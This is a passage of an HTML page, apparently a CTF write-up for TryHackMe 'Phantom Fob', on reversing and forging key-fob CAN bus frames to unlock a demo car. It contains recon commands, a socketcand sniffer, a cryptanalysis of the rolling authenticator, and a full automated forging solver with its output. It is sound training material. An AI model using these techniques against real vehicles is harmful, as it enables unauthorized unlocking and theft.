+          <p>Each frame carries a counter, a per-second seed and an authenticator byte. Replaying yesterday's frame is useless.</p>
+        </li>
+        <li class="gcard" data-reveal>
+          <div class="gcard-top"><span></span><p class="hud faint">06</p></div>
+          <h3>The Weakness</h3>
+          <p>The authenticator is cleartext modular addition or XOR. One observed frame reveals the secret and lets us mint any command.</p>
+        </li>
+      </ol>
+    </div>
+  </section>
+
+  <!-- 03 WALKTHROUGH -->
+  <section id="walkthrough">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">03</span><span class="faint" aria-hidden="true"> / </span>Walkthrough</p>
+          <p class="hud faint rhs">Recon → Reverse → Forge</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>From sniffing the bus to <span class="app-hl">popping the doors</span>.</h2>
+      </div>
+
+      <div class="walk-grid">
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Scenario</span><span class="hud faint">CAN Bus 101</span></div>
+          <h3>One Shared Wire, Every ECU Listening</h3>
+          <p>
+            Modern vehicles use an internal broadcast network called the <strong>CAN Bus</strong> (Controller Area Network). Doors, dashboard, engine and immobiliser ECUs all shout messages onto the same shared wire, identified by an arbitration <strong>CAN ID</strong> rather than a source/destination address.
+          </p>
+          <p>
+            We are plugged into a demo vehicle holding a fob with <strong>Lock</strong>, <strong>Horn</strong>, <strong>Immobiliser Arm</strong> and <strong>Immobiliser Disarm</strong> — but <strong>no Unlock button</strong>. The manufacturer claims per-second rolling codes mean Unlock <em>"can't be copied."</em> Our job: watch the bus, reverse how door commands are authenticated, and craft Unlock ourselves.
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Attacker Setup</span><span class="hud faint">10.49.185.201 · AttackBox</span></div>
+          <h3>Why <span class="inline-code">ip link</span> Shows No CAN Device</h3>
+          <p>
+            Checking <span class="inline-code">ip link</span> / <span class="inline-code">ifconfig</span> on the attacker machine shows <span class="inline-code">ens5</span>, <span class="inline-code">docker0</span> and <span class="inline-code">veth*</span> pairs — <strong>no <span class="inline-code">can0</span> or <span class="inline-code">vcan0</span></strong>. Nothing is misconfigured.
+          </p>
+          <p>
+            The virtual CAN interface (<span class="inline-code">vcan0</span>) lives inside the remote lab container, not on our attacker host. We reach it over the VPN using <strong>socketcand</strong>, a daemon that bridges Linux SocketCAN interfaces over plain TCP.
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 01 · Enumeration</span><span class="hud faint">nmap -Pn -p-</span></div>
+          <h3>Mapping the Exposed Services</h3>
+          <p>
+            A full TCP scan against the target reveals three open ports. SSH (<span class="inline-code">22/tcp</span>) is a distraction with no credentials in scope. The real attack surface is:
+          </p>
+          <ul>
+            <li><strong><span class="inline-code">8080/tcp</span></strong> — Flask <strong>Instrument Cluster</strong> web dashboard &amp; key-fob HTTP control API.</li>
+            <li><strong><span class="inline-code">29536/tcp</span></strong> — <strong>socketcand</strong> default port: raw remote access to the vehicle's <span class="inline-code">vcan0</span> bus.</li>
+          </ul>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 02 · Web API</span><span class="hud faint">Flask · Port 8080</span></div>
+          <h3>Probing the Instrument Cluster</h3>
+          <p>Browsing <span class="inline-code">http://10.49.169.148:8080/</span> shows a live cluster UI backed by three routes:</p>
+          <ul>
+            <li><span class="inline-code">GET /</span> — dashboard with the four fob buttons.</li>
+            <li><span class="inline-code">POST /press</span> — accepts JSON <span class="inline-code">{"button":"LOCK"}</span>. Asking for <span class="inline-code">"UNLOCK"</span> returns <span class="inline-code">{"msg":"no such control","ok":false}</span>.</li>
+            <li><span class="inline-code">GET /events</span> — Server-Sent Events stream of <em>cooked</em> vehicle state (<span class="inline-code">locked</span>, <span class="inline-code">immob</span>, <span class="inline-code">horn</span>, <span class="inline-code">speed</span>, <span class="inline-code">flag</span>) — an ideal oracle to confirm forged frames.</li>
+          </ul>
+        </article>
+      </div>
+
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud">Terminal · Recon &amp; Fob API</span>
+          <button class="copy-btn" type="button" data-copy-target="recon-code">Copy</button>
+        </div>
+        <pre id="recon-code"><span class="prompt">root@ip-10-49-185-201:~#</span> export TARGET=10.49.169.148
+<span class="prompt">root@ip-10-49-185-201:~#</span> nmap -Pn -p- --min-rate 4000 -T4 $TARGET
+PORT      STATE SERVICE
+22/tcp    open  ssh
+8080/tcp  open  http-proxy
+29536/tcp open  unknown        <span class="cmt"># socketcand — the CAN bus gateway</span>
+
+<span class="prompt">root@ip-10-49-185-201:~#</span> curl -s -X POST http://$TARGET:8080/press -H 'Content-Type: application/json' -d '{"button":"LOCK"}'
+{"msg":"OK","ok":true}
+<span class="prompt">root@ip-10-49-185-201:~#</span> curl -s -X POST http://$TARGET:8080/press -H 'Content-Type: application/json' -d '{"button":"UNLOCK"}'
+{"msg":"no such control","ok":false}
+
+<span class="prompt">root@ip-10-49-185-201:~#</span> curl -sN --max-time 2 http://$TARGET:8080/events
+data: {"locked": true, "immob": true, "horn": false, "speed": 29.3, "turn": 0, "fps": 194, "seen_ids": 9, "flag": null}</pre>
+      </div>
+
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr><th>CAN ID</th><th>Observed Rate</th><th>Role on the Bus</th><th>Action</th></tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><code>0x227</code> · <code>0x321</code> · <code>0x16F</code> · <code>0x3D2</code> · <code>0x096</code></td>
+              <td>Continuous</td>
+              <td>Decoy ECU chatter with rolling / random-looking payloads</td>
+              <td><span class="tag-cell">Ignore</span></td>
+            </tr>
+            <tr>
+              <td><code>0x39E</code></td>
+              <td>~5 / sec</td>
+              <td>Vehicle <strong>status</strong> broadcast: <code>b0</code>=doors, <code>b1</code>=immobiliser, <code>b2</code>=horn, <code>b3=0xA5</code></td>
+              <td><span class="tag-cell">Read-only</span></td>
+            </tr>
+            <tr>
+              <td><code>0x565</code></td>
+              <td>~1.1 / sec</td>
+              <td>Cleartext rolling window counter feed (used by the <code>0x421</code> fob layout)</td>
+              <td><span class="tag-cell">Timing oracle</span></td>
+            </tr>
+            <tr>
+              <td><strong><code>0x5CE</code></strong> <span class="faint">(or <code>0x421</code>)</span></td>
+              <td>On button press only</td>
+              <td><strong>Key-fob command frames</strong> (8-byte DLC)</td>
+              <td><span class="tag-cell ok">Target</span></td>
+            </tr>
+          </tbody>
+        </table>
+      </div>
+
+      <div class="walk-grid">
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 03 · Bus Access</span><span class="hud faint">socketcand · :29536</span></div>
+          <h3>Attaching to <span class="inline-code">vcan0</span> over TCP</h3>
+          <p>
+            socketcand speaks a tiny line protocol wrapped in angle brackets. On connect it greets us with <span class="inline-code">&lt; hi &gt;</span>. We open the bus by name and switch to raw mode:
+          </p>
+          <div class="formula">server → &lt; hi &gt;<br>client → &lt; open vcan0 &gt; &nbsp;→ server: &lt; ok &gt;<br>client → &lt; rawmode &gt; &nbsp;&nbsp;&nbsp;→ server: &lt; ok &gt;</div>
+          <p>
+            <strong>Gotcha:</strong> use a space, not a colon — <span class="inline-code">&lt; open vcan0 &gt;</span>, never <span class="inline-code">&lt; open: vcan0 &gt;</span>. Frames then stream continuously as <span class="inline-code">&lt; frame ID sec.usec HEXDATA &gt;</span>, and we transmit with <span class="inline-code">&lt; send ID DLC b0 b1 ... &gt;</span>.
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 04 · Correlation</span><span class="hud faint">Press &amp; Diff</span></div>
+          <h3>Finding the Fob in a Sea of Decoys</h3>
+          <p>
+            The bus is noisy: IDs <span class="inline-code">227</span>, <span class="inline-code">321</span>, <span class="inline-code">16F</span>, <span class="inline-code">3D2</span> and <span class="inline-code">096</span> chatter constantly with random-looking payloads. Instead of decoding noise, we <strong>correlate</strong>: snapshot traffic, fire <span class="inline-code">POST /press</span> for <span class="inline-code">LOCK</span>, and look for the ID that fires <em>only</em> in lockstep with button presses.
+          </p>
+          <p>
+            That isolates the key fob immediately — <strong><span class="inline-code">0x5CE</span></strong> on current builds (older/other builds use <strong><span class="inline-code">0x421</span></strong>; both layouts are reversed below).
+          </p>
+        </article>
+      </div>
+
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud">sniff.py · Minimal socketcand Raw Stream Client</span>
+          <button class="copy-btn" type="button" data-copy-target="sniff-code">Copy</button>
+        </div>
+        <pre id="sniff-code">import socket
+
+s = socket.create_connection(("10.49.169.148", 29536), timeout=10)
+print(s.recv(1024).decode())               # &lt; hi &gt;
+s.sendall(b"&lt; open vcan0 &gt;\n")
+print(s.recv(1024).decode())               # &lt; ok &gt;
+s.sendall(b"&lt; rawmode &gt;\n")
+
+while True:
+    data = s.recv(4096)
+    if data:
+        print(data.decode(errors="ignore"), end="")</pre>
+      </div>
+
+      <div class="walk-grid">
+        <article class="wcard full" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 05 · Dead End</span><span class="hud faint">Status ≠ Command</span></div>
+          <h3>Why Spoofing <span class="inline-code">0x39E</span> Doesn't Unlock the Car</h3>
+          <p>
+            Watching <span class="inline-code">0x39E</span> while locking and arming shows a clean layout: <span class="inline-code">01 01 00 A5 00 00 00 00</span> (byte 0 = doors locked, byte 1 = immobiliser armed, byte 2 = horn, byte 3 = constant <span class="inline-code">0xA5</span>). Flooding <span class="inline-code">&lt; send 39E 8 00 00 00 a5 00 00 00 00 &gt;</span> makes the Flask dashboard <em>display</em> <strong>UNLOCKED</strong>, because the dashboard is just a passive bus listener.
+          </p>
+          <blockquote>
+            <strong>Trap avoided:</strong> <span class="inline-code">0x39E</span> is the car <em>reporting</em> its state, not accepting it. Spoofing it fools the UI only — the real door controller never unlocks and <strong>no flag is released</strong>. We must forge a valid command on the fob's own CAN ID.
+          </blockquote>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 06 · Frame Layout A</span><span class="hud faint">Fob ID 0x5CE</span></div>
+          <h3>Mapping the 8-Byte Fob Frame</h3>
+          <p>Pressing each button and capturing the resulting <span class="inline-code">0x5CE</span> frames gives:</p>
+          <pre>LOCK         → 2b 86 1f ff ed c7 d1 <span class="ok">90</span>
+HORN         → 2c 88 1f b4 25 c7 d1 <span class="ok">10</span>
+IMMOB_ARM    → 2d 50 1f c1 ec c7 d1 <span class="ok">01</span>
+IMMOB_DISARM → 38 b8 1f 03 88 c7 d1 <span class="ok">e8</span></pre>
+          <p>Repeated <span class="inline-code">LOCK</span> presses one second apart reveal which bytes are fixed, which count, and which reseed:</p>
+          <div class="byte-grid">
+            <div class="byte-cell hot"><span class="bi">b0</span><span class="bv">30</span><span class="br">cnt +1</span></div>
+            <div class="byte-cell seed"><span class="bi">b1</span><span class="bv">43</span><span class="br">seed hi</span></div>
+            <div class="byte-cell"><span class="bi">b2</span><span class="bv">1f</span><span class="br">fixed</span></div>
+            <div class="byte-cell seed"><span class="bi">b3</span><span class="bv">29</span><span class="br">seed lo</span></div>
+            <div class="byte-cell hot"><span class="bi">b4</span><span class="bv">d9</span><span class="br">auth</span></div>
+            <div class="byte-cell"><span class="bi">b5</span><span class="bv">c7</span><span class="br">fixed</span></div>
+            <div class="byte-cell"><span class="bi">b6</span><span class="bv">d1</span><span class="br">fixed</span></div>
+            <div class="byte-cell hot"><span class="bi">b7</span><span class="bv">90</span><span class="br">cmd</span></div>
+          </div>
+          <p>
+            <span class="inline-code">b2</span> (<span class="inline-code">1f</span>) and <span class="inline-code">b5..b6</span> (<span class="inline-code">c7 d1</span>) never change. <span class="inline-code">b0</span> increments by 1 per frame. <span class="inline-code">(b1, b3)</span> form a 16-bit rolling seed that stays constant within a wall-clock second and jumps on the next second — literally <em>"codes change every second."</em>
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Frame Layout B</span><span class="hud faint">Alternate Build · Fob ID 0x421</span></div>
+          <h3>The XOR Variant on <span class="inline-code">0x421</span></h3>
+          <p>If your instance's fob fires on <span class="inline-code">0x421</span> (e.g. Horn = <span class="inline-code">1e e5 2d 99 b6 59 3f 76</span>), the same logic applies with shifted byte positions:</p>
+          <div class="byte-grid">
+            <div class="byte-cell seed"><span class="bi">b0</span><span class="bv">1e</span><span class="br">win code</span></div>
+            <div class="byte-cell hot"><span class="bi">b1</span><span class="bv">e5</span><span class="br">auth</span></div>
+            <div class="byte-cell"><span class="bi">b2</span><span class="bv">2d</span><span class="br">fixed</span></div>
+            <div class="byte-cell"><span class="bi">b3</span><span class="bv">99</span><span class="br">fixed</span></div>
+            <div class="byte-cell seed"><span class="bi">b4</span><span class="bv">b6</span><span class="br">win code</span></div>
+            <div class="byte-cell hot"><span class="bi">b5</span><span class="bv">59</span><span class="br">cnt +1</span></div>
+            <div class="byte-cell hot"><span class="bi">b6</span><span class="bv">3f</span><span class="br">cmd</span></div>
+            <div class="byte-cell"><span class="bi">b7</span><span class="bv">76</span><span class="br">fixed</span></div>
+          </div>
+          <p>
+            Here <span class="inline-code">(b0, b4)</span> are per-window constants tied to the <span class="inline-code">0x565</span> broadcast (~0.9s window), <span class="inline-code">b5</span> is the frame counter, <span class="inline-code">b6</span> is the command, and <span class="inline-code">b1</span> is the authenticator.
+          </p>
+          <p><strong>Button opcodes across both builds:</strong></p>
+          <div class="table-wrap">
+            <table>
+              <thead><tr><th>Button</th><th>0x5CE (b7)</th><th>0x421 (b6)</th></tr></thead>
+              <tbody>
+                <tr><td>LOCK</td><td><code>0x90</code></td><td><code>0xCD</code></td></tr>
+                <tr><td>HORN</td><td><code>0x10</code></td><td><code>0x3F</code></td></tr>
+                <tr><td>IMMOB_ARM</td><td><code>0x01</code></td><td><code>0xBF</code></td></tr>
+                <tr><td>IMMOB_DISARM</td><td><code>0xE8</code></td><td><code>0x53</code></td></tr>
+                <tr><td><strong>UNLOCK (hidden)</strong></td><td><strong><code>0x29</code></strong></td><td>swept <code>00–FF</code></td></tr>
+              </tbody>
+            </table>
+          </div>
+        </article>
+
+        <article class="wcard full" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 07 · Cryptanalysis</span><span class="hud faint">One Frame Recovers the Secret</span></div>
+          <h3>Inverting the Rolling Authenticator</h3>
+          <p>
+            Naive replay fails because the per-second seed expires. Naive command-flipping fails because changing <span class="inline-code">cmd</span> or <span class="inline-code">cnt</span> invalidates the authenticator byte. To see how the authenticator is computed, press <strong>different buttons within the same second</strong>:
+          </p>
+          <pre><span class="cmt"># Same second (785), rolling base (b1, b3) = (97, af) on 0x5CE:</span>
+cnt=0x63 (99)   cmd=0x10 (HORN)        →  b4=0x66 (102)
+cnt=0x64 (100)  cmd=0x01 (IMMOB_ARM)   →  b4=0x58 (88)
+cnt=0x65 (101)  cmd=0x90 (LOCK)        →  b4=0xe8 (232)</pre>
+          <p>
+            Byte 4 is a simple per-message authenticator binding the counter and command to a per-second secret <span class="inline-code">S</span>. Every sample fits an 8-bit modular sum:
+          </p>
+          <div class="formula">b4 = (cnt + cmd + S) mod 256 &nbsp;&nbsp;⇒&nbsp;&nbsp; S = (b4 − cnt − cmd) mod 256</div>
+          <p>
+            Solving from the Horn sample: <span class="inline-code">S = (0x66 − 0x63 − 0x10) &amp; 0xFF = (−13) &amp; 0xFF = 0xF3</span>. Checking the other two: <span class="inline-code">(0x64 + 0x01 + 0xF3) &amp; 0xFF = 0x58</span> ✓ and <span class="inline-code">(0x65 + 0x90 + 0xF3) &amp; 0xFF = 0xE8</span> ✓.
+          </p>
+          <hr>
+          <p>
+            <strong>On the <span class="inline-code">0x421</span> XOR build:</strong> within one <span class="inline-code">0x565</span> window, <span class="inline-code">b1 ^ cnt</span> is constant for repeated presses of the same button, and XORing with <span class="inline-code">cmd</span> yields the same key across all buttons:
+          </p>
+          <div class="formula">b1 = cnt ^ key ^ cmd &nbsp;&nbsp;⇒&nbsp;&nbsp; key = b1 ^ cnt ^ cmd</div>
+          <p>
+            For example, in window <span class="inline-code">0xAD</span>: Horn gives <span class="inline-code">K = 0x86 → 0x86 ^ 0x3F = 0xB9</span>, and Lock gives <span class="inline-code">K = 0x74 → 0x74 ^ 0xCD = 0xB9</span>. Same <span class="inline-code">key = 0xB9</span> ✓.
+          </p>
+          <div class="callout">
+            <p class="hud">Core Weakness · Invertible Cleartext Auth</p>
+            <p>
+              Both schemes are <strong>fully invertible from a single sniffed frame</strong>. The counter, command and authenticator all travel in cleartext in the same 8-byte payload. No brute force or key cracking is needed — one legitimate button press hands us the current window's seed bytes and secret, letting us mint valid frames for <em>any</em> command byte.
+            </p>
+          </div>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 08 · Proof of Forge</span><span class="hud faint">Horn as an Oracle</span></div>
+          <h3>Validating on Something Harmless First</h3>
+          <p>
+            Before touching the doors, prove the forge end-to-end on the Horn. Suppose we sniff a legitimate LOCK press:
+          </p>
+          <pre>LOCK → 69 af 1f 7a cf c7 d1 90
+cnt0 = 0x69   base = (af, 7a)   b4 = 0xcf   cmd = 0x90</pre>
+          <p>Recover <span class="inline-code">S</span>, bump the counter to <span class="inline-code">0x6A</span>, set <span class="inline-code">cmd = 0x10</span> (Horn), and recompute <span class="inline-code">b4</span>:</p>
+          <pre>S   = (0xCF - 0x69 - 0x90) &amp; 0xFF = 0xD6
+b4' = (0x6A + 0x10 + 0xD6) &amp; 0xFF = 0x50</pre>
+          <p>
+            Sending <span class="inline-code">&lt; send 5CE 8 6a af 1f 7a 50 c7 d1 10 &gt;</span> flips <span class="inline-code">"horn": true</span> on <span class="inline-code">/events</span>. The ECU accepted our forged frame as authentic — byte layout, formula and injection syntax are all confirmed.
+          </p>
+        </article>
+
+        <article class="wcard" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 09 · Sweep Gotchas</span><span class="hud faint">Timing &amp; Immobiliser</span></div>
+          <h3>Two Traps That Break Naive Sweeps</h3>
+          <p>The four known opcodes have no arithmetic relationship to Unlock, so we sweep all 256 candidate command bytes. Two details decide whether it works:</p>
+          <ol>
+            <li>
+              <strong>The ~0.9–1.0s window expiry:</strong> capture, secret derivation and injection must happen inside the <em>same</em> rolling window. A <span class="inline-code">sleep()</span> between sniffing LOCK and sending invalidates the seed. Batch all <span class="inline-code">&lt; send ... &gt;</span> lines in one <span class="inline-code">sendall()</span> immediately after the LOCK frame arrives.
+            </li>
+            <li>
+              <strong>Immobiliser lockout:</strong> sending <span class="inline-code">IMMOB_ARM</span> (<span class="inline-code">0x01</span> / <span class="inline-code">0xBF</span>) early in a <span class="inline-code">0x00–0xFF</span> sweep arms the immobiliser, and an armed immobiliser silently refuses door unlocks. Press <span class="inline-code">IMMOB_DISARM</span> + <span class="inline-code">LOCK</span> first, then <strong>skip the LOCK and IMMOB_ARM opcodes</strong> during the sweep.
+            </li>
+          </ol>
+        </article>
+
+        <article class="wcard full" data-reveal>
+          <div class="wcard-head"><span class="hud app-hl">Step 10 · Unlock &amp; Flag</span><span class="hud faint">cmd = 0x29 Accepted</span></div>
+          <h3>Doors Pop at <span class="inline-code">0x29</span></h3>
+          <p>
+            For each candidate opcode, increment <span class="inline-code">cnt</span> by 1, copy the fresh per-second seed bytes from the just-sniffed LOCK frame, and compute <span class="inline-code">b4 = (cnt + cand + S) &amp; 0xFF</span> (or <span class="inline-code">b1 = cnt ^ key ^ cand</span>). When candidate <strong><span class="inline-code">0x29</span></strong> hits on <span class="inline-code">0x5CE</span>, the door ECU unlocks:
+          </p>
+          <pre>data: {"locked": false, "immob": false, "horn": false, ..., "flag": "<span class="ok">THM{C4r_H4cking_is_kind4_c00l}</span>"}</pre>
+          <p>
+            The moment the genuine unlock executes, <span class="inline-code">locked</span> drops to <span class="inline-code">false</span> and the flag is published to <span class="inline-code">/events</span> (and released on the bus). Below is the complete automated solver — it uses only the Python standard library and <strong>auto-detects both the <span class="inline-code">0x5CE</span> additive and <span class="inline-code">0x421</span> XOR builds</strong>.
+          </p>
+        </article>
+      </div>
+
+      <div class="codeblock">
+        <div class="codebar">
+          <span class="hud">solve.py · Full Auto-Detecting Phantom Fob Exploit</span>
+          <div class="code-actions">
+            <a class="code-link" href="solve.py" download>Download</a>
+            <button class="copy-btn" type="button" data-copy-target="exploit-code">Copy</button>
+          </div>
+        </div>
+        <pre id="exploit-code">#!/usr/bin/env python3
+"""TryHackMe: Phantom Fob — automated CAN bus rolling-code forge &amp; unlock solver."""
+import os, sys, socket, time, re, json, threading, urllib.request
+from collections import Counter
+
+HOST = sys.argv[1] if len(sys.argv) &gt; 1 else os.environ.get("TARGET", "10.49.169.148")
+HTTP_PORT, CAN_PORT = 8080, 29536
+frames, state, found = [], {}, [None]
+frames_lock = threading.Lock()
+FLAG_RE = re.compile(r"[A-Za-z0-9_]{2,8}\{[^}\r\n]{3,80}\}")
+FRAME_RE = re.compile(r"&lt; frame ([0-9A-Fa-f]+) ([0-9.]+) ([0-9A-Fa-f]+) &gt;")
+
+def press(btn):
+    req = urllib.request.Request(
+        f"http://{HOST}:{HTTP_PORT}/press",
+        data=json.dumps({"button": btn}).encode(),
+        headers={"Content-Type": "application/json"}, method="POST")
+    return urllib.request.urlopen(req, timeout=5).read()
+
+s = socket.create_connection((HOST, CAN_PORT), timeout=10)
+s.settimeout(3)
+def read_gt():
+    b = b""
+    while b"&gt;" not in b:
+        c = s.recv(4096)
+        if not c: break
+        b += c
+    return b
+
+read_gt()                                            # &lt; hi &gt;
+s.sendall(b"&lt; open vcan0 &gt;"); read_gt()              # &lt; ok &gt;
+s.sendall(b"&lt; rawmode &gt;"); time.sleep(0.25)          # &lt; ok &gt; + stream
+s.settimeout(0.1)
+
+def reader():
+    buf, tails = b"", {}
+    while True:
+        try: d = s.recv(65536)
+        except socket.timeout: continue
+        except OSError: return
+        if not d: return
+        buf += d
+        if b"&gt;" not in buf: continue
+        end = buf.rfind(b"&gt;") + 1
+        chunk, buf = buf[:end], buf[end:]
+        for m in FRAME_RE.finditer(chunk.decode("latin1")):
+            cid, hx = m.group(1).upper(), m.group(3).upper()
+            with frames_lock:
+                frames.append((cid, hx))
+                if len(frames) &gt; 20000: del frames[:10000]
+            raw = bytes.fromhex(hx).decode("latin1")
+            tails[cid] = (tails.get(cid, "") + raw)[-128:]
+            hit = FLAG_RE.search(tails[cid])
+            if hit: found[0] = hit.group(0)
+
+def sse():
+    while True:
+        try:
+            r = urllib.request.urlopen(f"http://{HOST}:{HTTP_PORT}/events", timeout=60)
+            for line in r:
+                line = line.decode(errors="ignore").strip()
+                hit = FLAG_RE.search(line)
+                if hit: found[0] = hit.group(0)
+                if line.startswith("data:"):
+                    j = json.loads(line[5:].strip())
+                    state.update(j)
+                    if j.get("flag"): found[0] = j["flag"]
+        except Exception:
+            time.sleep(0.5)
+
+threading.Thread(target=reader, daemon=True).start()
+threading.Thread(target=sse, daemon=True).start()
+time.sleep(1.2)
+
+def grab(btn, fid=None, settle=0.16):
+    with frames_lock: n0 = len(frames)
+    press(btn)
+    t0 = time.time()
+    while time.time() - t0 &lt; settle:
+        time.sleep(0.02)
+        if fid:
+            with frames_lock:
+                if any(i == fid for i, _ in frames[n0:]):
+                    time.sleep(0.03)  # let burst finish
+                    break
+    with frames_lock: new = frames[n0:]
+    if fid is None: return new
+    c = [bytes.fromhex(h) for i, h in new if i == fid and len(h) == 16]
+    return c[-1] if c else None
+
+# 1) Correlate button presses with bus traffic to find the fob CAN ID
+with frames_lock: bg = set(i for i, _ in frames)
+hits = []
+for _ in range(3):
+    ids = [i for i, _ in grab("LOCK") if i not in bg]
+    if ids: hits.append(ids[-1])
+    time.sleep(0.15)
+if not hits:
+    with frames_lock: rates = Counter(i for i, _ in frames)
+    quiet = {i for i, n in rates.items() if n &lt;= 4}
+    for _ in range(3):
+        hits += [i for i, _ in grab("LOCK") if i in quiet]
+if not hits: raise SystemExit("[-] Could not isolate fob CAN ID.")
+fid = Counter(hits).most_common(1)[0][0]
+print(f"[+] Fob CAN ID: 0x{fid}")
+
+# 2) Reverse counter index, command index, and auth formula (mod-256 sum or XOR)
+layout = None
+for _ in range(6):
+    seq = [(b, grab(b, fid)) for b in ["LOCK", "HORN", "LOCK", "IMMOB_DISARM"]]
+    for k in range(len(seq) - 2):
+        (n0, f0), (n1, f1), (n2, f2) = seq[k:k+3]
+        if not (f0 and f1 and f2) or n0 != n2 or n0 == n1: continue
+        for ci in range(8):
+            d1, d2 = (f1[ci] - f0[ci]) &amp; 0xff, (f2[ci] - f1[ci]) &amp; 0xff
+            if d1 == 0 or d1 != d2: continue
+            for cmd in range(8):
+                if cmd == ci or not (f0[cmd] == f2[cmd] != f1[cmd]): continue
+                for ai in range(8):
+                    if ai in (ci, cmd): continue
+                    if len({(f[ai] - f[ci] - f[cmd]) &amp; 0xff for f in (f0, f1, f2)}) == 1:
+                        layout = ("ADD", ci, cmd, ai); break
+                    if len({f[ai] ^ f[ci] ^ f[cmd] for f in (f0, f1, f2)}) == 1:
+                        layout = ("XOR", ci, cmd, ai); break
+                if layout: break
+            if layout: break
+        if layout: break
+    if layout: break
+if not layout: raise SystemExit("[-] Layout derivation failed; re-run.")
+mode, ci, cmd_i, ai = layout
+print(f"[+] Formula: {mode} | counter=b{ci}, cmd=b{cmd_i}, auth=b{ai}")
+
+ops = {b: grab(b, fid)[cmd_i] for b in ["LOCK", "HORN", "IMMOB_ARM", "IMMOB_DISARM"]}
+print("[+] Opcodes:", {k: f"0x{v:02x}" for k, v in ops.items()})
+
+# 3) Disarm immobiliser, lock doors, then sweep command space inside live window
+skip = {ops["LOCK"], ops["IMMOB_ARM"]}
+for rnd in range(1, 11):
+    press("IMMOB_DISARM"); time.sleep(0.15)
+    f = grab("LOCK", fid)
+    c0, m0, a0 = f[ci], f[cmd_i], f[ai]
+    sec = (a0 - c0 - m0) &amp; 0xff if mode == "ADD" else (a0 ^ c0 ^ m0)
+    out, c = [], c0
+    unlocked_at = None
+    for cand in range(256):
+        if cand in skip: continue
+        c = (c + 1) &amp; 0xff
+        fr = bytearray(f)
+        fr[ci], fr[cmd_i] = c, cand
+        fr[ai] = (c + cand + sec) &amp; 0xff if mode == "ADD" else (c ^ sec ^ cand)
+        out.append("&lt; send %s 8 %s &gt;\n" % (fid, " ".join("%02x" % x for x in fr)))
+    s.sendall("".join(out).encode())
+    for _ in range(20):
+        time.sleep(0.05)
+        if state.get("locked") is False and unlocked_at is None:
+            unlocked_at = time.time()
+        if found[0] or state.get("flag"):
+            print(f"\n[+] DOORS UNLOCKED! FLAG: {found[0] or state['flag']}")
+            sys.exit(0)
+        if unlocked_at and time.time() - unlocked_at &gt; 1.0:
+            print("[+] Doors unlocked; latest state:", state)
+    print(f"[-] Round {rnd} window expired or no unlock:", {k: state.get(k) for k in ("locked", "immob")})
+print("[-] Re-run to retry window timing.")</pre>
+      </div>
+
+      <div class="codeblock" style="border-top:0">
+        <div class="codebar">
+          <span class="hud">Terminal · Running the Exploit</span>
+          <button class="copy-btn" type="button" data-copy-target="run-code">Copy</button>
+        </div>
+        <pre id="run-code"><span class="prompt">root@ip-10-49-185-201:~#</span> python3 solve.py 10.49.169.148
+[+] Fob CAN ID: 0x5CE
+[+] Formula: ADD | counter=b0, cmd=b7, auth=b4
+[+] Opcodes: {'LOCK': '0x90', 'HORN': '0x10', 'IMMOB_ARM': '0x01', 'IMMOB_DISARM': '0xe8'}
+
+[+] DOORS UNLOCKED! FLAG: <span class="ok">THM{C4r_H4cking_is_kind4_c00l}</span></pre>
+      </div>
+    </div>
+  </section>
+
+  <!-- 04 COMMANDS -->
+  <section id="commands">
+    <span class="section-rule" aria-hidden="true"></span>
+    <div class="frame">
+      <span class="tick tick-l" aria-hidden="true"></span><span class="tick tick-r" aria-hidden="true"></span>
+      <div class="eyebrow">
+        <div class="eyebrow-in">
+          <p class="hud muted"><span class="faint">04</span><span class="faint" aria-hidden="true"> / </span>Command &amp; Protocol Cheat Sheet</p>
+          <p class="hud faint rhs">Recon · HTTP · socketcand</p>
+        </div>
+      </div>
+
+      <div class="sec-head">
+        <h2 data-reveal>Commands &amp; frames used on <span class="app-hl">Phantom Fob</span>.</h2>
+      </div>
+
+      <div class="table-wrap">
+        <table>
+          <thead>
+            <tr>
+              <th>Command / Frame</th>
+              <th>Purpose</th>
+              <th>Example Used</th>
+            </tr>
+          </thead>
+          <tbody>
+            <tr>
+              <td><code>nmap -Pn -p-</code></td>
+              <td>Discover all open TCP ports on the lab target without ICMP ping dependency.</td>
+              <td><code>22, 8080, 29536/tcp open</code></td>
+            </tr>
+            <tr>
+              <td><code>curl -X POST /press</code></td>
+              <td>Trigger a physical fob button via the Flask API to generate known-plaintext CAN frames.</td>
+              <td><code>-d '{"button":"LOCK"}'</code> → <code>{"ok":true}</code></td>
+            </tr>
+            <tr>
+              <td><code>curl -sN /events</code></td>
+              <td>Stream cooked vehicle state over SSE; acts as an oracle for horn, immobiliser, lock &amp; flag.</td>
+              <td><code>data: {"locked":false,"flag":"THM{...}"}</code></td>
+            </tr>
+            <tr>
+              <td><code>&lt; open vcan0 &gt;</code></td>
+              <td>Bind the socketcand TCP session to the virtual CAN interface <code>vcan0</code>.</td>
+              <td>Server replies <code>&lt; ok &gt;</code></td>
+            </tr>
+            <tr>
+              <td><code>&lt; rawmode &gt;</code></td>
+              <td>Start raw frame streaming and enable raw frame transmission.</td>
